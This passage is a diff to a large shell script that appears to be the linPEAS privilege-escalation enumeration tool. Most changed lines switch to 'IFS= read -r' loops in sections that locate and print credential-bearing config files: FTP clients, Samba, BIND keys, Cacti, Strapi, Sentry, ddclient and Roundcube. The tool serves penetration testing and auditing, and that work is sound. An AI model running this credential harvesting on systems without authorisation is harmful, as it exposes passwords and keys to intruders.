+    if ! [ "`echo \"$PSTORAGE_FTP\" | grep -E \"ffftp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ffftp.ini"; fi; fi; printf "%s" "$PSTORAGE_FTP" | grep -E "ffftp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ffftp\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FTP\" | grep -E \"ftp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ftp.ini"; fi; fi; printf "%s" "$PSTORAGE_FTP" | grep -E "ftp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ftp\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FTP\" | grep -E \"ftp\.config$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ftp.config"; fi; fi; printf "%s" "$PSTORAGE_FTP" | grep -E "ftp\.config$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ftp\.config$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FTP\" | grep -E \"sites\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sites.ini"; fi; fi; printf "%s" "$PSTORAGE_FTP" | grep -E "sites\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sites\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FTP\" | grep -E \"wcx_ftp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "wcx_ftp.ini"; fi; fi; printf "%s" "$PSTORAGE_FTP" | grep -E "wcx_ftp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,wcx_ftp\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FTP\" | grep -E \"winscp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "winscp.ini"; fi; fi; printf "%s" "$PSTORAGE_FTP" | grep -E "winscp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,winscp\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_FTP\" | grep -E \"ws_ftp\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ws_ftp.ini"; fi; fi; printf "%s" "$PSTORAGE_FTP" | grep -E "ws_ftp\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ws_ftp\.ini$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_SAMBA" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Samba Files (limit 70)"
     smbstatus 2>/dev/null
-    if ! [ "`echo \"$PSTORAGE_SAMBA\" | grep -E \"smb\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "smb.conf"; fi; fi; printf "%s" "$PSTORAGE_SAMBA" | grep -E "smb\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,smb\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E -i "^[[:space:]]*(browseable|read only|writable|guest ok|enable privileges|create mask|directory mask|logon script|magic script|magic output|wide links|allow insecure wide links|force user|include)[[:space:]]*=" | head -n 30 | sed -${E} "s,browseable.*yes|read only.*no|writable.*yes|guest ok.*yes|enable privileges.*yes|create mask.*|directory mask.*|logon script.*|magic script.*|magic output.*|wide links.*yes|allow insecure wide links.*yes|force user[[:space:]]*=[[:space:]]*root,${SED_RED},g" | sed -${E} "s,browseable.*no|read only.*yes|writable.*no|guest ok.*no|enable privileges.*no,${SED_GOOD},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SAMBA\" | grep -E \"smb\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "smb.conf"; fi; fi; printf "%s" "$PSTORAGE_SAMBA" | grep -E "smb\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,smb\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E -i "^[[:space:]]*(browseable|read only|writable|guest ok|enable privileges|create mask|directory mask|logon script|magic script|magic output|wide links|allow insecure wide links|force user|include)[[:space:]]*=" | head -n 30 | sed -${E} "s,browseable.*yes|read only.*no|writable.*yes|guest ok.*yes|enable privileges.*yes|create mask.*|directory mask.*|logon script.*|magic script.*|magic output.*|wide links.*yes|allow insecure wide links.*yes|force user[[:space:]]*=[[:space:]]*root,${SED_RED},g" | sed -${E} "s,browseable.*no|read only.*yes|writable.*no|guest ok.*no|enable privileges.*no,${SED_GOOD},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_SAMBA_INCLUDED_CONFIGURATION_POLICIES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Samba included configuration policies Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_SAMBA_INCLUDED_CONFIGURATION_POLICIES\" | grep -E \"\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.conf"; fi; fi; printf "%s" "$PSTORAGE_SAMBA_INCLUDED_CONFIGURATION_POLICIES" | grep -E "\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E -i "^[[:space:]]*(include|force user|wide links|allow insecure wide links|browseable|read only|writable|guest ok)[[:space:]]*=" | head -n 30 | sed -${E} "s,wide links.*yes|allow insecure wide links.*yes|force user[[:space:]]*=[[:space:]]*root,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SAMBA_INCLUDED_CONFIGURATION_POLICIES\" | grep -E \"\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.conf"; fi; fi; printf "%s" "$PSTORAGE_SAMBA_INCLUDED_CONFIGURATION_POLICIES" | grep -E "\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E -i "^[[:space:]]*(include|force user|wide links|allow insecure wide links|browseable|read only|writable|guest ok)[[:space:]]*=" | head -n 30 | sed -${E} "s,wide links.*yes|allow insecure wide links.*yes|force user[[:space:]]*=[[:space:]]*root,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_RCLONE_CONFIGURATION_CANDIDATES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Rclone configuration candidates Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_RCLONE_CONFIGURATION_CANDIDATES\" | grep -E \"rclone\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "rclone.conf"; fi; fi; printf "%s" "$PSTORAGE_RCLONE_CONFIGURATION_CANDIDATES" | grep -E "rclone\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,rclone\.conf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_RCLONE_CONFIGURATION_CANDIDATES\" | grep -E \"rclone\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "rclone.conf"; fi; fi; printf "%s" "$PSTORAGE_RCLONE_CONFIGURATION_CANDIDATES" | grep -E "rclone\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,rclone\.conf$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_DNS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing DNS Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_DNS\" | grep -E \"bind$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "bind"; fi; fi; printf "%s" "$PSTORAGE_DNS" | grep -E "bind$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,bind$,${SED_RED},"; find "$f" -name "*" | while read ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; done; echo "";find "$f" -name "*.key" | while read ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "named.conf*" | while read ff; do ls -ld "$ff" | sed -${E} "s,named.conf.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#|//" | sed -${E} "s,allow-query|allow-recursion|allow-transfer|zone-statistics|file .*,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_DNS\" | grep -E \"bind$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "bind"; fi; fi; printf "%s" "$PSTORAGE_DNS" | grep -E "bind$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,bind$,${SED_RED},"; find "$f" -name "*" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "named.conf*" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,named.conf.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#|//" | sed -${E} "s,allow-query|allow-recursion|allow-transfer|zone-statistics|file .*,${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_SEEDDMS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing SeedDMS Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_SEEDDMS\" | grep -E \"seeddms.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "seeddms*"; fi; fi; printf "%s" "$PSTORAGE_SEEDDMS" | grep -E "seeddms.*$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,seeddms.*$,${SED_RED},"; find "$f" -name "settings.xml" | while read ff; do ls -ld "$ff" | sed -${E} "s,settings.xml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "=" | sed -${E} "s,[pP][aA][sS][sS],${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SEEDDMS\" | grep -E \"seeddms.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "seeddms*"; fi; fi; printf "%s" "$PSTORAGE_SEEDDMS" | grep -E "seeddms.*$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,seeddms.*$,${SED_RED},"; find "$f" -name "settings.xml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,settings.xml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "=" | sed -${E} "s,[pP][aA][sS][sS],${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_DDCLIENT" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Ddclient Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_DDCLIENT\" | grep -E \"ddclient\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ddclient.conf"; fi; fi; printf "%s" "$PSTORAGE_DDCLIENT" | grep -E "ddclient\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ddclient\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*password.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_DDCLIENT\" | grep -E \"ddclient\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ddclient.conf"; fi; fi; printf "%s" "$PSTORAGE_DDCLIENT" | grep -E "ddclient\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ddclient\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*password.*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_SENTRY" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Sentry Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_SENTRY\" | grep -E \"sentry$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sentry"; fi; fi; printf "%s" "$PSTORAGE_SENTRY" | grep -E "sentry$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sentry$,${SED_RED},"; find "$f" -name "config.yml" | while read ff; do ls -ld "$ff" | sed -${E} "s,config.yml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,*key*,${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_SENTRY\" | grep -E \"sentry\.conf\.py$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sentry.conf.py"; fi; fi; printf "%s" "$PSTORAGE_SENTRY" | grep -E "sentry\.conf\.py$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sentry\.conf\.py$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,[pP][aA][sS][sS].*|[uU][sS][eE][rR].*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SENTRY\" | grep -E \"sentry$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sentry"; fi; fi; printf "%s" "$PSTORAGE_SENTRY" | grep -E "sentry$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sentry$,${SED_RED},"; find "$f" -name "config.yml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config.yml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,*key*,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_SENTRY\" | grep -E \"sentry\.conf\.py$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sentry.conf.py"; fi; fi; printf "%s" "$PSTORAGE_SENTRY" | grep -E "sentry\.conf\.py$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sentry\.conf\.py$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,[pP][aA][sS][sS].*|[uU][sS][eE][rR].*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_STRAPI" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Strapi Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_STRAPI\" | grep -E \"environments$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "environments"; fi; fi; printf "%s" "$PSTORAGE_STRAPI" | grep -E "environments$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,environments$,${SED_RED},"; find "$f" -name "custom.json" | while read ff; do ls -ld "$ff" | sed -${E} "s,custom.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "database.json" | while read ff; do ls -ld "$ff" | sed -${E} "s,database.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "request.json" | while read ff; do ls -ld "$ff" | sed -${E} "s,request.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "response.json" | while read ff; do ls -ld "$ff" | sed -${E} "s,response.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "security.json" | while read ff; do ls -ld "$ff" | sed -${E} "s,security.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "server.json" | while read ff; do ls -ld "$ff" | sed -${E} "s,server.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_STRAPI\" | grep -E \"environments$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "environments"; fi; fi; printf "%s" "$PSTORAGE_STRAPI" | grep -E "environments$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,environments$,${SED_RED},"; find "$f" -name "custom.json" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,custom.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "database.json" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,database.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "request.json" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,request.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "response.json" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,response.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "security.json" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,security.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";find "$f" -name "server.json" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,server.json,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,username.*|[pP][aA][sS][sS].*|secret.*,${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_CACTI" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Cacti Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_CACTI\" | grep -E \"cacti$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "cacti"; fi; fi; printf "%s" "$PSTORAGE_CACTI" | grep -E "cacti$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,cacti$,${SED_RED},"; find "$f" -name "config.php" | while read ff; do ls -ld "$ff" | sed -${E} "s,config.php,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";find "$f" -name "config.php.dist" | while read ff; do ls -ld "$ff" | sed -${E} "s,config.php.dist,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";find "$f" -name "installer.php" | while read ff; do ls -ld "$ff" | sed -${E} "s,installer.php,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";find "$f" -name "check_all_pages" | while read ff; do ls -ld "$ff" | sed -${E} "s,check_all_pages,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_CACTI\" | grep -E \"cacti$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "cacti"; fi; fi; printf "%s" "$PSTORAGE_CACTI" | grep -E "cacti$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,cacti$,${SED_RED},"; find "$f" -name "config.php" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config.php,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";find "$f" -name "config.php.dist" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config.php.dist,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";find "$f" -name "installer.php" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,installer.php,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";find "$f" -name "check_all_pages" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,check_all_pages,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E "database_pw|database_user|database_pass|database_type|database_default|detabase_hostname|database_port|database_ssl" | sed -${E} "s,database_pw.*|database_user.*|database_pass.*,${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_ROUNDCUBE" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Roundcube Files (limit 70)"
     printf '%s\n' 'Roundcube: db_dsnw is a database credential; des_key matters with readable encrypted session state. Values are redacted.'
-    if ! [ "`echo \"$PSTORAGE_ROUNDCUBE\" | grep -E \"roundcube$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "roundcube"; fi; fi; printf "%s" "$PSTORAGE_ROUNDCUBE" | grep -E "roundcube$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,roundcube$,${SED_RED},"; find "$f" -name "config.inc.php" | while read ff; do ls -ld "$ff" | sed -${E} "s,config.inc.php,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E 'db_dsnw|des_key|cipher_method|session_storage' | awk 'match($0, /^[[:space:]]*\$config[[:space:]]*\[[[:space:]]*["\047](db_dsnw|des_key|cipher_method|session_storage)["\047][[:space:]]*\][[:space:]]*=/) {
+    if ! [ "`echo \"$PSTORAGE_ROUNDCUBE\" | grep -E \"roundcube$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "roundcube"; fi; fi; printf "%s" "$PSTORAGE_ROUNDCUBE" | grep -E "roundcube$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,roundcube$,${SED_RED},"; find "$f" -name "config.inc.php" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config.inc.php,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E 'db_dsnw|des_key|cipher_method|session_storage' | awk 'match($0, /^[[:space:]]*\$config[[:space:]]*\[[[:space:]]*["\047](db_dsnw|des_key|cipher_method|session_storage)["\047][[:space:]]*\][[:space:]]*=/) {
   key = $0;
   sub(/^[[:space:]]*\$config[[:space:]]*\[[[:space:]]*["\047]/, "", key);
   sub(/["\047][[:space:]]*\].*$/, "", key);
@@ -21003,15 +21003,15 @@ fi
 
 if [ "$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Webmin administration configuration Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION\" | grep -E \"webmin\.acl$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "webmin.acl"; fi; fi; printf "%s" "$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION" | grep -E "webmin\.acl$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,webmin\.acl$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION\" | grep -E \"miniserv\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "miniserv.conf"; fi; fi; printf "%s" "$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION" | grep -E "miniserv\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,miniserv\.conf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION\" | grep -E \"webmin\.acl$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "webmin.acl"; fi; fi; printf "%s" "$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION" | grep -E "webmin\.acl$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,webmin\.acl$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION\" | grep -E \"miniserv\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "miniserv.conf"; fi; fi; printf "%s" "$PSTORAGE_WEBMIN_ADMINISTRATION_CONFIGURATION" | grep -E "miniserv\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,miniserv\.conf$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing PostgreSQL NSS configuration Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION\" | grep -E \"nss-pgsql\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nss-pgsql.conf"; fi; fi; printf "%s" "$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION" | grep -E "nss-pgsql\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nss-pgsql\.conf$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION\" | grep -E \"nss-pgsql-root\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nss-pgsql-root.conf"; fi; fi; printf "%s" "$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION" | grep -E "nss-pgsql-root\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nss-pgsql-root\.conf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION\" | grep -E \"nss-pgsql\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nss-pgsql.conf"; fi; fi; printf "%s" "$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION" | grep -E "nss-pgsql\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nss-pgsql\.conf$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION\" | grep -E \"nss-pgsql-root\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nss-pgsql-root.conf"; fi; fi; printf "%s" "$PSTORAGE_POSTGRESQL_NSS_CONFIGURATION" | grep -E "nss-pgsql-root\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nss-pgsql-root\.conf$,${SED_RED},"; done; echo "";
 fi
 
 
@@ -21019,210 +21019,210 @@ if [ "$PSTORAGE_COBBLER" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Cobbler Files (limit 70)"
     if grep -Eq "^[[:space:]]*(module[[:space:]]*[:=]|authentication[[:space:]]*:)[[:space:]]*authn_ldap([[:space:]]|$)" /etc/cobbler/modules.conf /etc/cobbler/settings /etc/cobbler/settings.yaml 2>/dev/null && [ -f /etc/cobbler/ldap.conf ]; then ls -ld /etc/cobbler/ldap.conf; fi
     if [ -f /var/lib/cobbler/web.ss ]; then ls -ld /var/lib/cobbler/web.ss; fi
-    if ! [ "`echo \"$PSTORAGE_COBBLER\" | grep -E \"modules\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "modules.conf"; fi; fi; printf "%s" "$PSTORAGE_COBBLER" | grep -E "modules\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,modules\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "^[[:space:]]*(\\[(authentication|authorization)\\]|module[[:space:]]*=[[:space:]]*auth(n|z)_[[:alnum:]_]+)" | head -n 20; done; echo "";
